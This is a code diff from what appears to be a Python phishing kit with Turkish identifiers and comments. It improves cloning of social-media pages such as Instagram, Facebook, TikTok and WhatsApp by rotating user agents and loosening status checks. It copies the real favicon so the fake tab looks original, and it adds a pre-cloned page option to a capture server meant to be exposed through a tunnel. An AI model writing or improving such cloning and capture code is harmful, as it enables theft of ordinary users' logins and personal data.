@@ -216,16 +216,37 @@ def klon_al(url):
         "Mozilla/5.0 (Linux; Android 13; Pixel 7) AppleWebKit/537.36 "
         "(KHTML, like Gecko) Chrome/124.0.0.0 Mobile Safari/537.36")
     basliklar["Accept-Language"] = "tr-TR,tr;q=0.9,en;q=0.8"
-    try:
-        r = requests.get(url, headers=basliklar, timeout=12, allow_redirects=True)
-        if r.status_code != 200:
-            return None
-        sayfa, taban = r.text, r.url
-    except Exception:
+    # V2.400.0: Çoklu UA denemesi — farklı siteler farklı UA'lar için
+    # farklı yanıtlar veriyor. Mobil UA bazı sitelerde 400 döndürüyor.
+    ua_listesi = [
+        # Mobil UA (Instagram, TikTok için iyi)
+        ("Mozilla/5.0 (Linux; Android 13; Pixel 7) AppleWebKit/537.36 "
+         "(KHTML, like Gecko) Chrome/124.0.0.0 Mobile Safari/537.36",
+         "tr-TR,tr;q=0.9,en;q=0.8"),
+        # Masaüstü UA (Facebook, WhatsApp için)
+        ("Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
+         "(KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
+         "tr-TR,tr;q=0.9,en-US;q=0.8,en;q=0.7"),
+    ]
+    r = None
+    for ua_str, lang in ua_listesi:
+        basliklar = dict(UA)
+        basliklar["User-Agent"] = ua_str
+        basliklar["Accept-Language"] = lang
+        basliklar["Accept"] = ("text/html,application/xhtml+xml,"
+                               "application/xml;q=0.9,*/*;q=0.8")
+        try:
+            r = requests.get(url, headers=basliklar, timeout=15,
+                             allow_redirects=True)
+            # V2.400.0: 200 VEYA 400 (Facebook/WhatsApp 400 döner ama sayfa
+            # kullanılabilir) — sadece 5xx (sunucu hatası) reddet
+            if r.status_code < 500 and len(r.text) > 1000:
+                break
+        except Exception:
+            continue
+    if r is None or r.status_code >= 500 or len(r.text) < 1000:
         return None
-
-    if len(sayfa) < 3000:
-        return None
+    sayfa, taban = r.text, r.url
 
     # V2.200.0: gerçek favicon'u yakala → sekme ikonu orijinal görünür
     m = re.search(r'<link[^>]+rel=["\'](?:shortcut )?icon["\'][^>]+href=["\']([^"\']+)',
@@ -600,17 +621,25 @@ def bos_port(tercih=VARSAYILAN_PORT, deneme=20):
     raise OSError(f"{tercih}-{tercih + deneme} aralığında boş port yok")
 
 
-def baslat(marka, yonlendirme, port=VARSAYILAN_PORT, klon_url=None, ayar=None):
+def baslat(marka, yonlendirme, port=VARSAYILAN_PORT, klon_url=None, ayar=None,
+            onceden_klon=None):
     """Sunucuyu başlat. (sunucu, thread, url, klon_var) döndürür.
 
     Port doluysa otomatik boş port seçilir; gerçek port `sunucu.server_address`
     üzerinden okunur (çağıran taraf tüneli doğru porta bağlar).
     `ayar`: V2.200.0 kullanıcı özelleştirmeleri (başlık, buton, renk...).
+    `onceden_klon`: V2.400.0 — önceden indirilmiş klon sayfası (tekrar indirme).
     """
     Yakalayici.marka = marka
     Yakalayici.yonlendirme = yonlendirme
     Yakalayici.ayar = dict(ayar or {})
-    Yakalayici.klon = klon_al(klon_url) if klon_url else None
+    # V2.400.0: Önceden indirilmiş klon varsa onu kullan, yoksa indir
+    if onceden_klon:
+        Yakalayici.klon = onceden_klon
+    elif klon_url:
+        Yakalayici.klon = klon_al(klon_url)
+    else:
+        Yakalayici.klon = None
     try:
         sunucu = ThreadingHTTPServer(("0.0.0.0", port), Yakalayici)
     except OSError:
